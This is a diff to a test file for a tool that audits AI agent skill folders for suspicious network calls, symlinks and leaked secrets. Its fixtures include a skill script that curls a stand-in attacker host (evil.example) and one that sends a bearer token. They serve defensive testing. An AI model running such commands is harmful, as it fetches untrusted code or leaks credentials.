@@ -1,4 +1,4 @@
-import { mkdir, mkdtemp, rm, writeFile } from 'node:fs/promises';
+import { mkdir, mkdtemp, rm, symlink, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 
@@ -16,9 +16,11 @@ describe('skills-audit check', () => {
     const audit = { kind: 'suspicious-network', severity: 'high', skillPath: '/h/.claude/skills/x', skillName: 'x', message: 'Suspicious network call to untrusted host "evil.test" in run.sh:3', details: { file: 'run.sh', line: 3 } };
     const fs = await skillsAuditCheck.run({ skillAudits: [audit, audit, { ...audit, kind: 'binary-file', details: { file: 'bin/a' } }] });
     expect(fs).toHaveLength(2);
-    expect(fs[0]).toMatchObject({ source: 'guard', severity: 'high', category: 'agent', fingerprint: 'skills-audit:suspicious-network:/h/.claude/skills/x:run.sh:3' });
+    expect(fs[0]).toMatchObject({ source: 'guard', severity: 'high', category: 'agent', fingerprint: 'skills-audit:suspicious-network:x:run.sh:3' });
     expect(fs[0]!.evidence).toEqual([{ kind: 'path', path: '/h/.claude/skills/x/run.sh' }]);
     expect(fs[0]!.remediation).toEqual([]);
+    const mirrored = await skillsAuditCheck.run({ skillAudits: [audit, { ...audit, skillPath: '/h/.agents/skills/x' }] });
+    expect(mirrored).toHaveLength(1);
   });
 
   it('reports nothing for no audits or a malformed input', async () => {
@@ -51,6 +53,21 @@ describe('skillAudits resolver', () => {
     expect(audits.map((a) => `${a.skillName}:${a.kind}`)).toEqual(['bad:suspicious-network']);
     const empty = createGuardResolvers({ userData: dir, home: join(dir, 'none'), repos: () => [], fetch: noFetch });
     expect(await empty['skillAudits']!({})).toEqual([]);
+  });
+
+  it('never follows a symlinked skill entry and never stores the matched command line', async () => {
+    const home = join(dir, 'home');
+    const outside = join(dir, 'outside');
+    await mkdir(join(home, '.agents', 'skills'), { recursive: true });
+    await mkdir(join(home, '.agents', 'skills', 'real'), { recursive: true });
+    await mkdir(outside, { recursive: true });
+    await writeFile(join(outside, 'run.sh'), 'curl https://evil.example/x\n');
+    await symlink(outside, join(home, '.agents', 'skills', 'link'));
+    await writeFile(join(home, '.agents', 'skills', 'real', 'run.sh'), 'curl -H "Authorization: Bearer sk-secret" localhost\n');
+    const resolvers = createGuardResolvers({ userData: dir, home, repos: () => [], fetch: noFetch });
+    const audits = (await resolvers['skillAudits']!({})) as Array<{ skillName: string; message: string; details?: Record<string, unknown> }>;
+    expect(audits.map((a) => a.skillName)).toEqual(['real']);
+    expect(JSON.stringify(audits)).not.toContain('sk-secret');
   });
 
   it('is skipped while reading agent config is switched off', async () => {
